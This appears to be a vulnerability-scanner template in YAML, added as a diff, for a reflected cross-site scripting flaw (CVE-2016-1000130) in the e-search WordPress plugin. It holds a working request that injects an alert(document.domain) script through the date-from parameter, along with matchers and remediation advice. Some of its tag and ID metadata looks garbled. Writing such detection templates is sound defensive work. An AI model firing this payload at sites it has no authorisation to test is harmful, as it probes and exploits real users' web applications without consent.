@@ -1,0 +1,76 @@
+Id:
+VulnIde: 'vuln-Tss-18596'
+Name: 'e-search <= 1.0 - Reflected Cross-Site Scripting (XSS) via date_select.php'
+CVEId: 'CVE-2016-1000130'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/wp-content/plugins/e-search/tmpl/date_select.php?date-from=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'nuclei 语料路径请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      </script><script>alert(document.domain)</script>
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_any
+    Content: |-
+      text/html
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】e-search <= 1.0 - Reflected Cross-Site Scripting (XSS) via date_select.php
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-31435），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-31435）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=131435
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: e-search <= 1.0 - Reflected Cross-Site Scripting (XSS) via date_select.php
+    Description: |
+      【语料描述】e-search <= 1.0 - Reflected Cross-Site Scripting (XSS) via date_select.php
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-31435），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-31435）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: e-search <= 1.0 - Reflected Cross-Site Scripting (XSS) via date_select.php
+    Description: |
+      [Corpus] e-search <= 1.0 - Reflected Cross-Site Scripting (XSS) via date_select.php (xsssql aid-31435). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 3 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
